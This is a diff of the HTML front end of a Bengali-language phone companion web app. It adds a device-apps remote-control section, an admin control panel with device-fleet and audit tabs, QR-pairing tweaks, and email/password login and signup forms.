@@ -45,6 +45,7 @@
       GoogleAuthProvider,
       signInWithEmailAndPassword,
       createUserWithEmailAndPassword,
+      sendPasswordResetEmail,
       updateProfile,
       signOut,
       setPersistence,
@@ -93,6 +94,7 @@
       GoogleAuthProvider,
       signInWithEmailAndPassword,
       createUserWithEmailAndPassword,
+      sendPasswordResetEmail,
       updateProfile,
       signOut,
       collection,
@@ -277,6 +279,14 @@
           <i class="ph ph-folder-open text-violet-400"></i>
           <span>ফাইল ম্যানেজার</span>
         </a>
+        <a href="#device-apps" class="hover:text-indigo-400 transition-colors flex items-center gap-1.5 text-indigo-300 font-semibold">
+          <i class="ph ph-app-window text-indigo-400"></i>
+          <span>📱 অ্যাপস</span>
+        </a>
+        <a href="#admin-panel" class="hover:text-amber-400 transition-colors flex items-center gap-1.5 text-amber-300 font-semibold">
+          <i class="ph ph-shield-check text-amber-400"></i>
+          <span>অ্যাডমিন প্যানেল</span>
+        </a>
         <a href="#features" class="hover:text-blue-400 transition-colors">ফিচারসমূহ</a>
         <a href="#booking-hub" class="hover:text-blue-400 transition-colors flex items-center gap-1.5 text-blue-300 font-semibold">
           <i class="ph ph-airplane-tilt text-blue-400"></i>
@@ -309,6 +319,17 @@
       </div>
     </div>
   </nav>
+
+  <!-- Global Admin Maintenance / Announcement Banner (Shown when Admin Maintenance Mode is ON) -->
+  <div id="globalAdminMaintenanceBanner" class="hidden relative z-30 bg-gradient-to-r from-amber-950/95 via-orange-950/90 to-rose-950/95 border-b border-amber-500/40 px-4 py-2.5 text-amber-100">
+    <div class="max-w-7xl mx-auto flex items-center justify-between gap-3 text-xs">
+      <div class="flex items-center gap-2 min-w-0">
+        <span class="px-2 py-0.5 rounded-full bg-amber-500/20 border border-amber-400/40 text-amber-300 font-extrabold text-[10px] shrink-0">🛡️ ADMIN NOTICE</span>
+        <span id="globalAdminMaintenanceText" class="font-semibold truncate">সিস্টেম মেইনটেন্যান্স নোটিশ সক্রিয় রয়েছে।</span>
+      </div>
+      <a href="#admin-panel" class="px-2.5 py-1 rounded-lg bg-amber-500/20 hover:bg-amber-500/30 border border-amber-400/30 text-amber-200 font-bold text-[10.5px] shrink-0 transition-all">অ্যাডমিন প্যানেল</a>
+    </div>
+  </div>
 
   <!-- Global Real-Time Floating Heads-Up Notification Toast (Visible anywhere on page) -->
   <div id="globalPageNotifToast" class="fixed top-20 right-4 left-4 sm:left-auto sm:w-96 z-[95] pointer-events-none transition-all duration-300 -translate-y-8 opacity-0 scale-95">
@@ -468,6 +489,10 @@
               <button type="button" onclick="scrollToFileManager()" class="px-2.5 py-1.5 rounded-xl bg-violet-500/15 hover:bg-violet-500/25 text-violet-300 border border-violet-500/30 text-[11px] font-semibold flex items-center gap-1 transition-all active:scale-95" title="মোবাইলের ফাইল ম্যানেজার দেখুন">
                 <i class="ph ph-folder-open text-sm"></i>
                 <span class="hidden sm:inline">ফাইল ম্যানেজার</span>
+              </button>
+              <button type="button" onclick="scrollToDeviceApps()" class="px-2.5 py-1.5 rounded-xl bg-indigo-500/15 hover:bg-indigo-500/25 text-indigo-300 border border-indigo-500/30 text-[11px] font-semibold flex items-center gap-1 transition-all active:scale-95" title="মোবাইলের অ্যাপস দেখুন ও কন্ট্রোল করুন">
+                <i class="ph ph-app-window text-sm"></i>
+                <span class="hidden sm:inline">অ্যাপস কন্ট্রোল</span>
               </button>
               <button type="button" onclick="toggleManualSessionPairInput()" class="px-2.5 py-1.5 rounded-xl bg-slate-800 hover:bg-slate-700 text-slate-200 border border-slate-700 text-[11px] font-semibold flex items-center gap-1 transition-all active:scale-95">
                 <i class="ph ph-key text-amber-400 text-sm"></i>
@@ -1308,16 +1333,20 @@
             <div id="inlineQrScanLaser" class="absolute left-0 right-0 h-1 bg-gradient-to-r from-transparent via-cyan-400 via-blue-500 to-transparent shadow-[0_0_12px_#38bdf8] opacity-0 pointer-events-none z-10 transition-opacity duration-200"></div>
 
             <div id="inlineQrSuccessOverlay" class="absolute inset-0 bg-emerald-950/95 backdrop-blur-sm flex flex-col items-center justify-center text-center p-3 opacity-0 pointer-events-none transition-all duration-500 scale-90 z-20">
-              <div class="w-14 h-14 rounded-full bg-emerald-500/20 border-2 border-emerald-400 flex items-center justify-center text-emerald-400 mb-2 relative">
-                <i class="ph ph-check-bold text-2xl animate-pulse"></i>
+              <div class="w-12 h-12 rounded-full bg-emerald-500/20 border-2 border-emerald-400 flex items-center justify-center text-emerald-400 mb-1.5 relative">
+                <i class="ph ph-check-bold text-xl animate-pulse"></i>
                 <span class="absolute inset-0 rounded-full border-2 border-emerald-400 animate-ping opacity-30"></span>
               </div>
               <h5 class="text-xs font-bold text-white mb-0.5">ডিভাইস পেয়ার্ড!</h5>
               <p class="text-[10px] text-emerald-300 font-medium">Samsung Galaxy S24</p>
-              <div class="mt-2 flex items-center gap-1 text-[9px] text-emerald-400/90 bg-emerald-900/50 px-2 py-0.5 rounded-full border border-emerald-500/30">
+              <div class="mt-1.5 flex items-center gap-1 text-[9px] text-emerald-400/90 bg-emerald-900/50 px-2 py-0.5 rounded-full border border-emerald-500/30">
                 <span class="w-1.5 h-1.5 rounded-full bg-emerald-400"></span>
                 <span>Syncing Live</span>
               </div>
+              <button type="button" onclick="initQrCode()" class="mt-2 px-2.5 py-1 rounded-lg bg-slate-900/90 hover:bg-slate-800 text-cyan-300 border border-cyan-500/40 text-[10px] font-semibold flex items-center gap-1 transition-all active:scale-95">
+                <i class="ph ph-qr-code text-xs"></i>
+                <span>নতুন QR দেখুন</span>
+              </button>
             </div>
 
             <div id="inlineQrExpiredOverlay" class="absolute inset-0 bg-slate-950/95 backdrop-blur-sm flex flex-col items-center justify-center text-center p-3 opacity-0 pointer-events-none transition-all duration-300 scale-95 z-20">
@@ -1380,21 +1409,21 @@
           <div class="flex flex-wrap items-center gap-3 pt-1">
             <div class="inline-flex items-center gap-2.5 px-3 py-2 rounded-xl bg-slate-950 border border-slate-800 text-xs">
               <span class="flex items-center gap-1.5 text-slate-300 font-medium">
-                <i id="inlineQrAutoRefreshIcon" class="ph ph-arrows-clockwise text-slate-400 text-sm transition-colors"></i>
+                <i id="inlineQrAutoRefreshIcon" class="ph ph-arrows-clockwise text-cyan-400 text-sm transition-colors"></i>
                 <span>Auto-Refresh (৬০ সে.)</span>
               </span>
               <button
                 type="button"
                 id="inlineQrAutoRefreshToggle"
                 role="switch"
-                aria-checked="false"
+                aria-checked="true"
                 aria-label="Toggle 60-second QR auto-refresh"
                 onclick="toggleQrAutoRefresh()"
-                class="relative inline-flex h-5 w-9 shrink-0 cursor-pointer rounded-full border-2 border-transparent bg-slate-700 transition-colors duration-200 ease-in-out focus:outline-none focus:ring-2 focus:ring-cyan-500/50"
+                class="relative inline-flex h-5 w-9 shrink-0 cursor-pointer rounded-full border-2 border-transparent bg-cyan-500 transition-colors duration-200 ease-in-out focus:outline-none focus:ring-2 focus:ring-cyan-500/50"
               >
-                <span id="inlineQrAutoRefreshKnob" class="pointer-events-none inline-block h-4 w-4 transform rounded-full bg-white shadow ring-0 transition duration-200 ease-in-out translate-x-0"></span>
+                <span id="inlineQrAutoRefreshKnob" class="pointer-events-none inline-block h-4 w-4 transform rounded-full bg-white shadow ring-0 transition duration-200 ease-in-out translate-x-4"></span>
               </button>
-              <span id="inlineQrAutoRefreshStatusLabel" class="text-[10px] font-mono text-slate-500">OFF</span>
+              <span id="inlineQrAutoRefreshStatusLabel" class="text-[10px] font-mono font-bold text-cyan-400">ON</span>
             </div>
 
             <button type="button" onclick="initQrCode()" class="px-4 py-2 rounded-xl bg-slate-800 hover:bg-slate-700 text-slate-100 border border-slate-700 text-xs font-semibold flex items-center gap-1.5 transition-all active:scale-95">
@@ -1652,6 +1681,174 @@
     </div>
   </div>
 
+  <!-- Mobile Device Apps Viewer & Remote Control Section -->
+  <section id="device-apps" class="relative z-10 py-6 sm:py-10 px-4 max-w-6xl mx-auto scroll-mt-24">
+    <div class="bg-slate-900/90 border border-slate-800/90 rounded-3xl p-4 sm:p-6 shadow-2xl backdrop-blur-xl">
+      <!-- Top Header -->
+      <div class="flex flex-wrap items-center justify-between gap-4 pb-4 border-b border-slate-800/80">
+        <div class="flex items-center gap-3 min-w-0">
+          <div class="w-11 h-11 rounded-2xl bg-gradient-to-br from-indigo-500/25 to-cyan-500/25 border border-indigo-500/35 flex items-center justify-center text-indigo-300 shrink-0 shadow-lg shadow-indigo-500/10">
+            <i class="ph ph-app-window text-2xl"></i>
+          </div>
+          <div class="min-w-0">
+            <div class="flex flex-wrap items-center gap-2">
+              <h2 class="text-base sm:text-lg font-extrabold text-white tracking-tight">মোবাইল ডিভাইস অ্যাপস ও রিমোট কন্ট্রোল</h2>
+              <span id="deviceAppsStatusBadge" class="text-[10px] px-2.5 py-0.5 rounded-full bg-slate-800 text-slate-400 border border-slate-700 font-semibold flex items-center gap-1.5">
+                <span class="w-1.5 h-1.5 rounded-full bg-slate-500"></span>
+                <span>অপেক্ষমাণ</span>
+              </span>
+            </div>
+            <p class="text-xs text-slate-400 mt-0.5">ফোনে ইনস্টল থাকা অ্যাপস দেখুন, সরাসরি ওপেন করুন, লক/আনলক করুন, অ্যাপ সেটিংস/Play Store খুলুন অথবা ওয়েব লিংক ফোনে পাঠান</p>
+          </div>
+        </div>
+
+        <div class="flex flex-wrap items-center gap-2">
+          <button type="button" onclick="sendDeviceAppsCommand('REFRESH_APPS')" class="px-3.5 py-1.5 rounded-xl bg-gradient-to-r from-indigo-600 to-cyan-600 hover:from-indigo-500 hover:to-cyan-500 text-white text-xs font-bold flex items-center gap-1.5 shadow-lg shadow-indigo-600/25 transition-all active:scale-95" title="মোবাইল থেকে সর্বশেষ অ্যাপ তালিকা আনুন">
+            <i class="ph ph-arrows-clockwise text-sm"></i>
+            <span>🔄 অ্যাপস রিফ্রেশ</span>
+          </button>
+        </div>
+      </div>
+
+      <!-- Quick Open URL on Phone Bar -->
+      <div class="mt-3 p-3 rounded-2xl bg-slate-950/75 border border-slate-800/90 flex flex-wrap items-center gap-2">
+        <div class="flex items-center gap-1.5 text-xs font-semibold text-cyan-300 shrink-0">
+          <i class="ph ph-globe text-base"></i>
+          <span>🌐 ফোনে লিংক খুলুন:</span>
+        </div>
+        <input type="text" id="openUrlOnPhoneInput" placeholder="https://example.com অথবা youtube.com" class="flex-1 min-w-[200px] bg-slate-900 border border-slate-700/80 focus:border-indigo-500 rounded-xl px-3 py-1.5 text-xs text-slate-100 placeholder:text-slate-500 focus:outline-none" onkeydown="if(event.key==='Enter'){submitOpenUrlOnPhone();}" />
+        <button type="button" onclick="submitOpenUrlOnPhone()" class="px-3.5 py-1.5 rounded-xl bg-indigo-600 hover:bg-indigo-500 text-white text-xs font-bold flex items-center gap-1.5 transition-all active:scale-95 shrink-0">
+          <i class="ph ph-paper-plane-right text-sm"></i>
+          <span>ফোনে ওপেন করুন</span>
+        </button>
+      </div>
+
+      <!-- Action Feedback Banner -->
+      <div id="deviceAppsActionBanner" class="hidden mt-3 px-3.5 py-2.5 rounded-2xl bg-emerald-950/50 border border-emerald-500/35 text-xs text-emerald-200 flex items-center justify-between gap-2">
+        <div class="flex items-center gap-2 min-w-0">
+          <i class="ph ph-check-circle text-emerald-400 text-base shrink-0"></i>
+          <span id="deviceAppsActionBannerText" class="truncate">--</span>
+        </div>
+      </div>
+
+      <!-- Search + Category Filter Strip -->
+      <div class="mt-3 p-3 rounded-2xl bg-slate-950/75 border border-slate-800/90 space-y-2.5">
+        <div class="flex flex-wrap items-center justify-between gap-2">
+          <div class="flex flex-wrap items-center gap-1.5" id="deviceAppsFilterBar">
+            <button type="button" onclick="setDeviceAppsFilter('ALL')" data-appcat="ALL" class="da-cat-btn px-2.5 py-1 rounded-lg text-[11px] font-semibold bg-indigo-600 text-white transition-all">সব অ্যাপস</button>
+            <button type="button" onclick="setDeviceAppsFilter('USER')" data-appcat="USER" class="da-cat-btn px-2.5 py-1 rounded-lg text-[11px] font-semibold bg-slate-900 text-slate-300 border border-slate-800 hover:bg-slate-800 transition-all">📱 ইউজার অ্যাপস</button>
+            <button type="button" onclick="setDeviceAppsFilter('SOCIAL')" data-appcat="SOCIAL" class="da-cat-btn px-2.5 py-1 rounded-lg text-[11px] font-semibold bg-slate-900 text-slate-300 border border-slate-800 hover:bg-slate-800 transition-all">💬 সোশ্যাল</button>
+            <button type="button" onclick="setDeviceAppsFilter('FINANCE')" data-appcat="FINANCE" class="da-cat-btn px-2.5 py-1 rounded-lg text-[11px] font-semibold bg-slate-900 text-slate-300 border border-slate-800 hover:bg-slate-800 transition-all">💳 ফিন্যান্স</button>
+            <button type="button" onclick="setDeviceAppsFilter('MEDIA')" data-appcat="MEDIA" class="da-cat-btn px-2.5 py-1 rounded-lg text-[11px] font-semibold bg-slate-900 text-slate-300 border border-slate-800 hover:bg-slate-800 transition-all">🎬 মিডিয়া</button>
+            <button type="button" onclick="setDeviceAppsFilter('LOCKED')" data-appcat="LOCKED" class="da-cat-btn px-2.5 py-1 rounded-lg text-[11px] font-semibold bg-slate-900 text-slate-300 border border-slate-800 hover:bg-slate-800 transition-all">🔒 লক করা</button>
+            <button type="button" onclick="setDeviceAppsFilter('SYSTEM')" data-appcat="SYSTEM" class="da-cat-btn px-2.5 py-1 rounded-lg text-[11px] font-semibold bg-slate-900 text-slate-300 border border-slate-800 hover:bg-slate-800 transition-all">⚙️ সিস্টেম</button>
+          </div>
+          <div class="relative w-full sm:w-64 shrink-0">
+            <i class="ph ph-magnifying-glass absolute left-3 top-1/2 -translate-y-1/2 text-slate-400 text-sm"></i>
+            <input type="text" id="deviceAppsSearchInput" oninput="onDeviceAppsSearchInput(this.value)" placeholder="অ্যাপ বা প্যাকেজ খুঁজুন..." class="w-full bg-slate-900 border border-slate-700/80 focus:border-indigo-500 rounded-xl pl-8 pr-3 py-1.5 text-xs text-slate-100 placeholder:text-slate-500 focus:outline-none" />
+          </div>
+        </div>
+      </div>
+
+      <!-- Apps Grid -->
+      <div id="deviceAppsGridContainer" class="mt-4 min-h-[200px]">
+        <!-- Populated dynamically by renderDeviceAppsSection() -->
+      </div>
+
+      <!-- Footer Stats -->
+      <div id="deviceAppsStatsBar" class="mt-4 pt-3 border-t border-slate-800/80 flex flex-wrap items-center justify-between gap-2 text-[11px] text-slate-400">
+        <span>কোনো মোবাইল সেশন কানেক্টেড নেই</span>
+      </div>
+    </div>
+  </section>
+
+  <!-- Unified Real-Time Admin Command Center Section -->
+  <section id="admin-panel" class="relative z-10 py-6 sm:py-10 px-4 max-w-6xl mx-auto scroll-mt-24">
+    <div class="bg-gradient-to-b from-slate-900/95 via-slate-900/95 to-slate-950/95 border border-amber-500/30 rounded-3xl p-4 sm:p-6 shadow-2xl backdrop-blur-xl relative overflow-hidden">
+      <!-- Subtle top ambient glow -->
+      <div class="pointer-events-none absolute -top-24 right-10 w-72 h-72 rounded-full bg-amber-500/10 blur-3xl"></div>
+      <div class="pointer-events-none absolute -bottom-24 left-10 w-72 h-72 rounded-full bg-indigo-500/10 blur-3xl"></div>
+
+      <!-- Command Center Header -->
+      <div class="relative flex flex-wrap items-center justify-between gap-4 pb-4 border-b border-slate-800/90">
+        <div class="flex items-center gap-3.5 min-w-0">
+          <div class="w-12 h-12 rounded-2xl bg-gradient-to-br from-amber-500/25 via-orange-500/20 to-indigo-500/25 border border-amber-400/40 flex items-center justify-center text-amber-300 shrink-0 shadow-lg shadow-amber-500/15">
+            <i class="ph ph-shield-check text-2xl"></i>
+          </div>
+          <div class="min-w-0">
+            <div class="flex flex-wrap items-center gap-2">
+              <h2 class="text-base sm:text-xl font-extrabold text-white tracking-tight">অ্যাডমিন কন্ট্রোল প্যানেল</h2>
+              <span id="adminSystemHealthBadge" class="text-[10px] px-2.5 py-0.5 rounded-full bg-emerald-500/20 text-emerald-300 border border-emerald-500/35 font-bold flex items-center gap-1.5">
+                <span class="w-1.5 h-1.5 rounded-full bg-emerald-400 animate-pulse"></span>
+                <span>সিস্টেম সক্রিয়</span>
+              </span>
+              <span id="adminEmailChip" class="text-[10px] px-2.5 py-0.5 rounded-full bg-slate-800 text-slate-300 border border-slate-700 font-mono">Admin Hub</span>
+            </div>
+            <p class="text-xs text-slate-400 mt-0.5">সকল কানেক্টেড ডিভাইস, লাইভ টেলিমেট্রি, গ্লোবাল ব্রডকাস্ট, সিকিউরিটি পলিসি এবং সিস্টেম অডিট এক জায়গা থেকে নিয়ন্ত্রণ করুন</p>
+          </div>
+        </div>
+
+        <div class="flex flex-wrap items-center gap-2">
+          <button type="button" onclick="toggleAdminPanelLockState()" id="adminLockToggleBtn" class="px-3 py-1.5 rounded-xl bg-slate-800 hover:bg-slate-700 text-amber-300 border border-amber-500/30 text-xs font-bold flex items-center gap-1.5 transition-all active:scale-95">
+            <i class="ph ph-lock-key text-sm"></i>
+            <span id="adminLockToggleBtnText">PIN সেট/লক</span>
+          </button>
+          <button type="button" onclick="refreshAllAdminTelemetry()" class="px-3.5 py-1.5 rounded-xl bg-gradient-to-r from-amber-500 to-orange-600 hover:from-amber-400 hover:to-orange-500 text-slate-950 text-xs font-extrabold flex items-center gap-1.5 shadow-lg shadow-amber-500/20 transition-all active:scale-95">
+            <i class="ph ph-arrows-clockwise text-sm"></i>
+            <span>🔄 সব রিফ্রেশ</span>
+          </button>
+        </div>
+      </div>
+
+      <!-- Optional PIN Lock Overlay (Only shown when user explicitly locks panel with a custom PIN) -->
+      <div id="adminLockGateCard" class="hidden relative mt-5 rounded-2xl bg-slate-950/90 border border-amber-500/35 p-6 sm:p-8 text-center">
+        <div class="w-14 h-14 mx-auto rounded-2xl bg-amber-500/15 border border-amber-500/30 flex items-center justify-center text-amber-300 mb-3">
+          <i class="ph ph-lock-key text-3xl"></i>
+        </div>
+        <h3 class="text-base font-extrabold text-white">অ্যাডমিন প্যানেল লক করা আছে</h3>
+        <p class="text-xs text-slate-400 mt-1 max-w-md mx-auto">কন্ট্রোল প্যানেল আনলক করতে আপনার নির্ধারিত অ্যাডমিন PIN কোড লিখুন।</p>
+        <div class="mt-4 flex flex-wrap items-center justify-center gap-2 max-w-xs mx-auto">
+          <input type="password" id="adminUnlockPinInput" maxlength="12" placeholder="PIN লিখুন..." class="flex-1 min-w-[140px] bg-slate-900 border border-slate-700 focus:border-amber-500 rounded-xl px-3.5 py-2 text-xs text-white placeholder:text-slate-500 focus:outline-none text-center tracking-widest" onkeydown="if(event.key==='Enter'){submitAdminPinUnlock();}" />
+          <button type="button" onclick="submitAdminPinUnlock()" class="px-4 py-2 rounded-xl bg-amber-500 hover:bg-amber-400 text-slate-950 text-xs font-extrabold transition-all">আনলক</button>
+        </div>
+        <p id="adminUnlockErrorMsg" class="hidden text-[11px] text-rose-400 font-semibold mt-2"></p>
+      </div>
+
+      <!-- Main Admin Workspace -->
+      <div id="adminWorkspaceBody" class="relative mt-4 space-y-4">
+        <!-- 5 Real-Time KPI Cards -->
+        <div id="adminKpiGrid" class="grid grid-cols-2 sm:grid-cols-3 lg:grid-cols-5 gap-2.5 sm:gap-3">
+          <!-- Dynamically rendered by renderAdminPanel() -->
+        </div>
+
+        <!-- Navigation Tabs -->
+        <div class="flex flex-wrap items-center gap-2 p-1.5 rounded-2xl bg-slate-950/85 border border-slate-800/90">
+          <button type="button" onclick="setAdminActiveTab('FLEET')" data-admintab="FLEET" class="admin-tab-btn px-3.5 py-2 rounded-xl text-xs font-bold bg-amber-500 text-slate-950 shadow-sm flex items-center gap-1.5 transition-all">
+            <i class="ph ph-devices text-sm"></i>
+            <span>ডিভাইস ফ্লিট</span>
+          </button>
+          <button type="button" onclick="setAdminActiveTab('BROADCAST')" data-admintab="BROADCAST" class="admin-tab-btn px-3.5 py-2 rounded-xl text-xs font-semibold text-slate-300 hover:bg-slate-800/80 flex items-center gap-1.5 transition-all">
+            <i class="ph ph-megaphone text-sm"></i>
+            <span>গ্লোবাল ব্রডকাস্ট</span>
+          </button>
+          <button type="button" onclick="setAdminActiveTab('POLICY')" data-admintab="POLICY" class="admin-tab-btn px-3.5 py-2 rounded-xl text-xs font-semibold text-slate-300 hover:bg-slate-800/80 flex items-center gap-1.5 transition-all">
+            <i class="ph ph-sliders-horizontal text-sm"></i>
+            <span>পলিসি ও সিকিউরিটি</span>
+          </button>
+          <button type="button" onclick="setAdminActiveTab('AUDIT')" data-admintab="AUDIT" class="admin-tab-btn px-3.5 py-2 rounded-xl text-xs font-semibold text-slate-300 hover:bg-slate-800/80 flex items-center gap-1.5 transition-all">
+            <i class="ph ph-terminal-window text-sm"></i>
+            <span>অডিট লগ ও এক্সপোর্ট</span>
+          </button>
+        </div>
+
+        <!-- Dynamic Tab Content Container -->
+        <div id="adminTabContentContainer" class="min-h-[260px]">
+          <!-- Rendered dynamically by renderAdminPanel() -->
+        </div>
+      </div>
+    </div>
+  </section>
+
   <!-- Interactive Full Web Companion Modal (Hidden by default, opened on click) -->
   <div id="webMessengerModal" class="fixed inset-0 z-[70] bg-slate-950/90 backdrop-blur-md hidden flex items-start sm:items-center justify-center p-2 sm:p-6 overflow-y-auto">
     <div class="bg-slate-900 border border-slate-800 w-full max-w-5xl rounded-2xl sm:rounded-3xl shadow-2xl overflow-hidden flex flex-col max-h-[94dvh] sm:max-h-[92vh] my-auto relative">
@@ -1736,16 +1933,20 @@
 
               <!-- Visual Success Animation Overlay inside QR Box -->
               <div id="qrSuccessOverlay" class="absolute inset-0 bg-emerald-950/95 backdrop-blur-sm flex flex-col items-center justify-center text-center p-3 opacity-0 pointer-events-none transition-all duration-500 scale-90 z-20">
-                <div class="w-14 h-14 rounded-full bg-emerald-500/20 border-2 border-emerald-400 flex items-center justify-center text-emerald-400 mb-2 relative">
-                  <i class="ph ph-check-bold text-2xl animate-pulse"></i>
+                <div class="w-12 h-12 rounded-full bg-emerald-500/20 border-2 border-emerald-400 flex items-center justify-center text-emerald-400 mb-1.5 relative">
+                  <i class="ph ph-check-bold text-xl animate-pulse"></i>
                   <span class="absolute inset-0 rounded-full border-2 border-emerald-400 animate-ping opacity-30"></span>
                 </div>
                 <h5 class="text-xs font-bold text-white mb-0.5">ডিভাইস পেয়ার্ড!</h5>
                 <p class="text-[10px] text-emerald-300 font-medium">Samsung Galaxy S24</p>
-                <div class="mt-2 flex items-center gap-1 text-[9px] text-emerald-400/90 bg-emerald-900/50 px-2 py-0.5 rounded-full border border-emerald-500/30">
+                <div class="mt-1.5 flex items-center gap-1 text-[9px] text-emerald-400/90 bg-emerald-900/50 px-2 py-0.5 rounded-full border border-emerald-500/30">
                   <span class="w-1.5 h-1.5 rounded-full bg-emerald-400"></span>
                   <span>Syncing Live</span>
                 </div>
+                <button type="button" onclick="initQrCode()" class="mt-2 px-2.5 py-1 rounded-lg bg-slate-900/90 hover:bg-slate-800 text-cyan-300 border border-cyan-500/40 text-[10px] font-semibold flex items-center gap-1 transition-all active:scale-95">
+                  <i class="ph ph-qr-code text-xs"></i>
+                  <span>নতুন QR দেখুন</span>
+                </button>
               </div>
 
               <!-- 60-Second Security Timeout Expired Overlay -->
@@ -1776,21 +1977,21 @@
             <div class="mt-2.5 flex items-center justify-center">
               <div class="inline-flex items-center gap-2.5 px-3 py-1.5 rounded-xl bg-slate-900/90 border border-slate-800 text-[11px]">
                 <span class="flex items-center gap-1.5 text-slate-300 font-medium">
-                  <i id="qrAutoRefreshIcon" class="ph ph-arrows-clockwise text-slate-400 text-sm transition-colors"></i>
+                  <i id="qrAutoRefreshIcon" class="ph ph-arrows-clockwise text-cyan-400 text-sm transition-colors"></i>
                   <span>Auto-Refresh (৬০ সে.)</span>
                 </span>
                 <button
                   type="button"
                   id="qrAutoRefreshToggle"
                   role="switch"
-                  aria-checked="false"
+                  aria-checked="true"
                   aria-label="Toggle 60-second QR auto-refresh"
                   onclick="toggleQrAutoRefresh()"
-                  class="relative inline-flex h-5 w-9 shrink-0 cursor-pointer rounded-full border-2 border-transparent bg-slate-700 transition-colors duration-200 ease-in-out focus:outline-none focus:ring-2 focus:ring-cyan-500/50"
+                  class="relative inline-flex h-5 w-9 shrink-0 cursor-pointer rounded-full border-2 border-transparent bg-cyan-500 transition-colors duration-200 ease-in-out focus:outline-none focus:ring-2 focus:ring-cyan-500/50"
                 >
-                  <span id="qrAutoRefreshKnob" class="pointer-events-none inline-block h-4 w-4 transform rounded-full bg-white shadow ring-0 transition duration-200 ease-in-out translate-x-0"></span>
+                  <span id="qrAutoRefreshKnob" class="pointer-events-none inline-block h-4 w-4 transform rounded-full bg-white shadow ring-0 transition duration-200 ease-in-out translate-x-4"></span>
                 </button>
-                <span id="qrAutoRefreshStatusLabel" class="text-[10px] font-mono text-slate-500">OFF</span>
+                <span id="qrAutoRefreshStatusLabel" class="text-[10px] font-mono font-bold text-cyan-400">ON</span>
               </div>
             </div>
 
@@ -2114,8 +2315,8 @@
             <i class="ph ph-user-circle-plus text-xl"></i>
           </div>
           <div>
-            <h3 class="text-sm font-bold text-white">যেকোনো অ্যাকাউন্টে লগইন</h3>
-            <p class="text-[11px] text-slate-400">যেকোনো Google বা ইমেইল অ্যাকাউন্ট ব্যবহার করুন</p>
+            <h3 class="text-sm font-bold text-white">জিমেইল ও পাসওয়ার্ড অ্যাকাউন্ট</h3>
+            <p class="text-[11px] text-slate-400">নতুন অ্যাকাউন্ট তৈরি করুন অথবা লগইন করুন</p>
           </div>
         </div>
         <button type="button" onclick="closeWebAccountModal()" aria-label="Close login modal" class="w-8 h-8 rounded-full bg-slate-800 hover:bg-slate-700 text-slate-300 flex items-center justify-center transition-colors">
@@ -2123,11 +2324,103 @@
         </button>
       </div>
 
-      <div class="p-6 space-y-5">
+      <div class="p-6 space-y-4">
         <!-- Inline Feedback Banner -->
         <div id="webLoginFeedbackBanner" class="hidden p-3 rounded-xl text-xs border"></div>
 
-        <!-- Option 1: Select Any Google Account -->
+        <!-- Auth Mode Switch Tabs: Login vs Create Account -->
+        <div class="grid grid-cols-2 gap-2 p-1 rounded-xl bg-slate-950 border border-slate-800">
+          <button type="button" id="tabWebAuthLogin" onclick="setWebAccountAuthTab('LOGIN')" class="py-2 rounded-lg text-xs font-bold bg-blue-600 text-white shadow transition-all">
+            🔑 লগইন করুন
+          </button>
+          <button type="button" id="tabWebAuthSignup" onclick="setWebAccountAuthTab('SIGNUP')" class="py-2 rounded-lg text-xs font-semibold text-slate-300 hover:text-white transition-all">
+            ✨ নতুন অ্যাকাউন্ট তৈরি
+          </button>
+        </div>
+
+        <!-- Tab 1: Login Form -->
+        <form id="webAnyAccountLoginForm" onsubmit="handleAnyAccountLoginSubmit(event)" class="space-y-3">
+          <div>
+            <label for="webLoginEmailInput" class="block text-[11px] font-semibold text-slate-300 mb-1">জিমেইল / ইমেইল অ্যাড্রেস</label>
+            <div class="relative">
+              <i class="ph ph-envelope-simple absolute left-3 top-2.5 text-slate-400 text-sm"></i>
+              <input type="email" id="webLoginEmailInput" required placeholder="example@gmail.com" class="w-full bg-slate-950 border border-slate-700 focus:border-cyan-500 rounded-xl pl-9 pr-3 py-2 text-xs text-white placeholder:text-slate-500 focus:outline-none transition-colors" />
+            </div>
+          </div>
+
+          <div>
+            <div class="flex items-center justify-between mb-1">
+              <label for="webLoginPasswordInput" class="block text-[11px] font-semibold text-slate-300">পাসওয়ার্ড</label>
+              <button type="button" onclick="handleWebForgotPassword()" class="text-[10.5px] text-cyan-400 hover:text-cyan-300 font-semibold">পাসওয়ার্ড ভুলে গেছেন?</button>
+            </div>
+            <div class="relative">
+              <i class="ph ph-lock-simple absolute left-3 top-2.5 text-slate-400 text-sm"></i>
+              <input type="password" id="webLoginPasswordInput" required minlength="6" placeholder="আপনার পাসওয়ার্ড লিখুন" class="w-full bg-slate-950 border border-slate-700 focus:border-cyan-500 rounded-xl pl-9 pr-10 py-2 text-xs text-white placeholder:text-slate-500 focus:outline-none transition-colors" />
+              <button type="button" onclick="toggleWebPasswordVisibility('webLoginPasswordInput', 'webLoginPassEyeIcon')" aria-label="Toggle password visibility" class="absolute right-2.5 top-2 text-slate-400 hover:text-slate-200">
+                <i id="webLoginPassEyeIcon" class="ph ph-eye text-base"></i>
+              </button>
+            </div>
+          </div>
+
+          <button type="submit" id="btnWebEmailLoginSubmit" class="w-full py-2.5 px-4 rounded-xl bg-gradient-to-r from-blue-600 to-cyan-600 hover:from-blue-500 hover:to-cyan-500 text-white font-bold text-xs flex items-center justify-center gap-2 shadow-lg shadow-blue-600/25 transition-all active:scale-95">
+            <i class="ph ph-sign-in text-base"></i>
+            <span>জিমেইল ও পাসওয়ার্ড দিয়ে লগইন করুন</span>
+          </button>
+        </form>
+
+        <!-- Tab 2: Create Account Form -->
+        <form id="webAnyAccountSignupForm" onsubmit="handleWebAccountSignUpSubmit(event)" class="hidden space-y-3">
+          <div>
+            <label for="webSignupNameInput" class="block text-[11px] font-semibold text-slate-300 mb-1">আপনার পুরো নাম</label>
+            <div class="relative">
+              <i class="ph ph-user absolute left-3 top-2.5 text-slate-400 text-sm"></i>
+              <input type="text" id="webSignupNameInput" required maxlength="120" placeholder="যেমন: রাকিব হাসান" class="w-full bg-slate-950 border border-slate-700 focus:border-cyan-500 rounded-xl pl-9 pr-3 py-2 text-xs text-white placeholder:text-slate-500 focus:outline-none transition-colors" />
+            </div>
+          </div>
+
+          <div>
+            <label for="webSignupEmailInput" class="block text-[11px] font-semibold text-slate-300 mb-1">জিমেইল / ইমেইল অ্যাড্রেস</label>
+            <div class="relative">
+              <i class="ph ph-envelope-simple absolute left-3 top-2.5 text-slate-400 text-sm"></i>
+              <input type="email" id="webSignupEmailInput" required placeholder="example@gmail.com" class="w-full bg-slate-950 border border-slate-700 focus:border-cyan-500 rounded-xl pl-9 pr-3 py-2 text-xs text-white placeholder:text-slate-500 focus:outline-none transition-colors" />
